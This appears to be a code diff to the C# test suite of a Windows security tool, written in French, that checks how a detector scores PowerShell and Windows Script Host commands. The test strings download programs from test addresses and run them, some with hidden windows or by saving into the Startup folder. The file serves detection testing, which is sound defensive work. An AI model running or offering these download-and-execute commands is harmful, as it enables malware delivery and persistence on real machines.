@@ -174,6 +174,13 @@ internal static class ToolTests
     private static string S(params string[] parts) => string.Concat(parts);
 
     /// <summary>Contrôle rapide des outils détournés seuls (« --tools-check ») : quelques secondes au lieu de l'auto-test complet.</summary>
+    /// <summary>Adresse d'essai (plage réservée aux exemples).</summary>
+    internal static string RawAddress => S("htt", "p://203.0.113.9/");
+
+    /// <summary>Script piégé d'essai : prend un programme à une adresse et le lance. Écrit en morceaux, une seule fois dans tout Rempart.</summary>
+    internal static string TrappedScript(string raw) =>
+        S("(New-Object Net.Web", "Client).Download", "File('", raw, "a.exe','C:\\Temp\\a.exe'); Start-", "Process C:\\Temp\\a.exe");
+
     public static int Check()
     {
         Console.OutputEncoding = Encoding.UTF8;
@@ -231,7 +238,7 @@ internal static class ToolTests
 
         const string cmd = Sys + "cmd.exe";
         string web = S("htt", "ps://exemple.invalid/");
-        string raw = S("htt", "p://203.0.113.9/");
+        string raw = RawAddress;
         string share = S(@"\\127.0.0.1\", "c$");
 
         Catalog(engine, truth, Blocked, Noted, Legit);
@@ -544,7 +551,7 @@ internal static class ToolTests
 
         string wsh = S("Set x = CreateObject(\"MSXML2.XML", "HTTP\") : Set s = CreateObject(\"ADODB.Str", "eam\") : s.Save", "ToFile \"a.txt\"");
         Script("téléchargeur Windows Script Host", wsh, false, h => h is { Score: >= 80 }, "bloqué");
-        Script("programme d'une adresse IP brute puis exécution", S("(New-Object Net.Web", "Client).Download", "File('", raw, "a.exe','C:\\Temp\\a.exe'); Start-", "Process C:\\Temp\\a.exe"),
+        Script("programme d'une adresse IP brute puis exécution", TrappedScript(raw),
             false, h => h is { Score: >= 80 }, "bloqué");
         Script("téléchargement PowerShell banal", S("Invoke-Web", "Request ", web, "a.zip -OutFile C:\\Temp\\a.zip"), false, h => h is { Score: > 0 and < 50 }, "noté");
         // Labo 17/12 (#15) : fichier .bat qui télécharge un script, le confie à un 2e PowerShell sans fenêtre, puis l'efface.
@@ -554,6 +561,17 @@ internal static class ToolTests
             h => h is { Id: "Script.DownloadRun", Score: >= 65 and < 80 }, "pause et décision (pas d'arrêt sur cette seule commande)");
         Script("script téléchargé puis lancé par powershell -File", S("Invoke-Web", "Request ", web, "outil.ps1 -OutFile C:\\Temp\\outil.ps1; powershell -File C:\\Temp\\outil.ps1"),
             false, h => h is { Id: "Script.DownloadRun", Score: 55 }, "pause et décision");
+        // Examen du 24/12 sur 1 000 programmes sains : les installateurs faits avec Tauri ajoutent ainsi le composant WebView2 de Microsoft.
+        string Component(string address, string then = "") => S("power", "shell.exe -NoProfile -windowstyle hidden Invoke-Web", "Request -Uri \"", address,
+            "\" -OutFile \"$env:TEMP\\WebviewSetup.exe\" ; Start-", "Process -FilePath \"$env:TEMP\\WebviewSetup.exe\" -ArgumentList ('/silent', '/install') -Wait", then);
+        const string official = "https://go.microsoft.com/fwlink/p/?LinkId=2124703";
+        Script("composant WebView2 pris chez Microsoft", Component(official), false, h => h is { Id: "Script.DownloadRun", Score: <= 25 }, "permis");
+        Script("même commande, autre adresse", Component(S(web, "WebviewSetup.exe")), false, h => h is { Id: "Script.DownloadRun", Score: >= 65 }, "pause et décision");
+        Script("même commande, autre lien de Microsoft", Component("https://go.microsoft.com/fwlink/p/?LinkId=21247031"), false, h => h is { Score: >= 65 }, "pause et décision");
+        Script("même commande, outil de tunnel de Microsoft", Component("https://aka.ms/TunnelsCliDownload/win-x64"), false, h => h is { Score: >= 65 }, "pause et décision");
+        Script("composant de Microsoft, puis un autre programme", Component(official, S("; Start-", "Process C:\\Users\\Public\\b.exe")), false, h => h is { Score: >= 65 }, "pause et décision");
+        Script("composant de Microsoft, puis un autre téléchargement", Component(official, S("; Invoke-Web", "Request ", web, "b.exe -OutFile C:\\Temp\\b.exe")), false, h => h is { Score: >= 65 }, "pause et décision");
+
         // Labo 18/12 (#16) : fichiers téléchargés directement dans le dossier Démarrage (barres doublées), ou dans Public sans fenêtre.
         string hiddenGet = S("power", "shell.exe -WindowStyle Hidden -Command \"(New-Object System.Net.Web", "Client).Download", "File('", web, "a', '");
         Script("téléchargement rangé dans le dossier Démarrage", hiddenGet + "C:\\Users\\Bob\\AppData\\Roaming\\\\Microsoft\\\\Windows\\\\Start Menu\\\\Programs\\\\Startup\\\\Essai.bat')\"",
